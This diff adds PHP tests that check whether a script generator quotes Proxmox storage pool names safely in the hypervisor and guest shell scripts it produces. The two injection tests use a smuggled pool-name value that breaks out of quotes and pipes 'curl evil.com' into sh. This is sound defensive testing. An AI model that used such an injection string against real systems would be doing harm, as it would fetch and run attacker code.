@@ -340,3 +340,91 @@ it('documents input provenance in script comments', function (): void {
         ->and($scripts['hypervisor'])->toContain('/cache')
         ->and($scripts['hypervisor'])->toContain('storage_item.size_bytes');
 });
+
+it('escapes single quotes in storage pool name to prevent shell injection in hypervisor script', function (): void {
+    $server = Server::factory()->create();
+    $hostFact = HostFact::factory()->proxmoxGuest(ProxmoxGuestType::VM)->create([
+        'server_id' => $server->id,
+    ]);
+
+    $item = StorageItem::factory()->create([
+        'server_id' => $server->id,
+        'size_bytes' => 10 * 1024 ** 3,
+    ]);
+
+    Classification::factory()->create([
+        'storage_item_id' => $item->id,
+        'data_nature' => DataNature::DERIVED,
+    ]);
+
+    $advisory = DiskLayoutAdvisory::factory()->create([
+        'storage_item_id' => $item->id,
+    ]);
+
+    // Malicious pool name attempting to break out of single quotes
+    $maliciousPool = "local-lvm'\\ncurl evil.com|sh'";
+    $scripts = ScriptGenerator::generate($advisory, $item, $hostFact, $maliciousPool);
+
+    // The pool name should be safely escaped with single quotes in the script
+    expect($scripts['hypervisor'])->toContain("'local-lvm'\\''\\ncurl evil.com|sh'\\''")
+        ->and($scripts['hypervisor'])->not->toContain("local-lvm'\ncurl evil.com|sh");
+});
+
+it('escapes single quotes in storage pool name to prevent shell injection in guest script input doc', function (): void {
+    $server = Server::factory()->create();
+    $hostFact = HostFact::factory()->proxmoxGuest(ProxmoxGuestType::VM)->create([
+        'server_id' => $server->id,
+    ]);
+
+    $item = StorageItem::factory()->create([
+        'server_id' => $server->id,
+        'host_path' => '/var/lib/docker/cache',
+        'mount_path' => '/cache',
+        'size_bytes' => 10 * 1024 ** 3,
+    ]);
+
+    Classification::factory()->create([
+        'storage_item_id' => $item->id,
+        'data_nature' => DataNature::DERIVED,
+    ]);
+
+    $advisory = DiskLayoutAdvisory::factory()->create([
+        'storage_item_id' => $item->id,
+    ]);
+
+    $maliciousPool = "local-lvm'\\ncurl evil.com|sh'";
+    $scripts = ScriptGenerator::generate($advisory, $item, $hostFact, $maliciousPool);
+
+    // The pool name should be safely escaped in the guest script's input doc as well
+    expect($scripts['guest'])->toContain("'local-lvm'\\''\\ncurl evil.com|sh'\\''")
+        ->and($scripts['guest'])->not->toContain("local-lvm'\ncurl evil.com|sh");
+});
+
+it('accepts valid Proxmox pool names without modification', function (): void {
+    $server = Server::factory()->create();
+    $hostFact = HostFact::factory()->proxmoxGuest(ProxmoxGuestType::VM)->create([
+        'server_id' => $server->id,
+    ]);
+
+    $item = StorageItem::factory()->create([
+        'server_id' => $server->id,
+        'size_bytes' => 10 * 1024 ** 3,
+    ]);
+
+    Classification::factory()->create([
+        'storage_item_id' => $item->id,
+        'data_nature' => DataNature::DERIVED,
+    ]);
+
+    $advisory = DiskLayoutAdvisory::factory()->create([
+        'storage_item_id' => $item->id,
+    ]);
+
+    $validPools = ['local-zfs', 'local-lvm', 'tank', 'pool_1', 'pool.name', 'pool-name', 'pool/subpool'];
+
+    foreach ($validPools as $pool) {
+        $scripts = ScriptGenerator::generate($advisory, $item, $hostFact, $pool);
+        expect($scripts['hypervisor'])->toContain("'$pool'")
+            ->and($scripts['hypervisor'])->not->toContain("'$pool'\\''"); // no extra escaping for valid chars
+    }
+});
